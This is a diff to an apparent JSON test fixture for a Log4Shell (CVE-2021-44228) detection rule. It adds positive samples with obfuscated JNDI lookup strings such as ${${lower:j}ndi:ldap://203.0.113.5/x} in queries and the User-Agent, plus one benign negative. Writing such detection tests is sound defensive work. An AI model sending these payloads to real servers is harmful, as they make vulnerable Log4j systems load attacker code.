@@ -1,5 +1,5 @@
 {
-  "note": "JNDI 조회(${jndi:, Log4Shell CVE-2021-44228)와 JNDI-Exploit-Kit 이 페이로드를 내주는 주소(SigmaHQ web_jndi_exploit). ${jndi: 와 User-Agent 는 여기서 더했다. ${${lower:j}ndi: 처럼 조각낸 표기는 걸리지 않는다.",
+  "note": "JNDI 조회(${jndi:, Log4Shell CVE-2021-44228)와 JNDI-Exploit-Kit 이 페이로드를 내주는 주소(SigmaHQ web_jndi_exploit). ${jndi: 와 User-Agent 는 여기서 더했다. ${${lower:j}ndi:, ${${::-j}ndi: 처럼 조각낸 표기도 본다.",
   "live": [
     {
       "path": "/",
@@ -95,6 +95,29 @@
       "status": 200,
       "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
       "query": "a=/*&x=%24%7Bjndi:ldap://203.0.113.5/a%7D&b=*/"
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/search",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+      "query": "q=${${lower:j}ndi:${lower:l}dap://203.0.113.5/x}"
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/search",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+      "query": "q=%24%7B%24%7B::-j%7D%24%7B::-n%7Ddi:ldap://203.0.113.5/x%7D"
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/",
+      "status": 200,
+      "user_agent": "${${upper:j}ndi:ldap://203.0.113.5/x}"
     }
   ],
   "negative": [
@@ -135,6 +158,14 @@
       "status": 200,
       "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
       "query": "x=${jndi:ldap://203.0.113.5/a}"
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/search",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+      "query": "q=${name}"
     }
   ]
 }
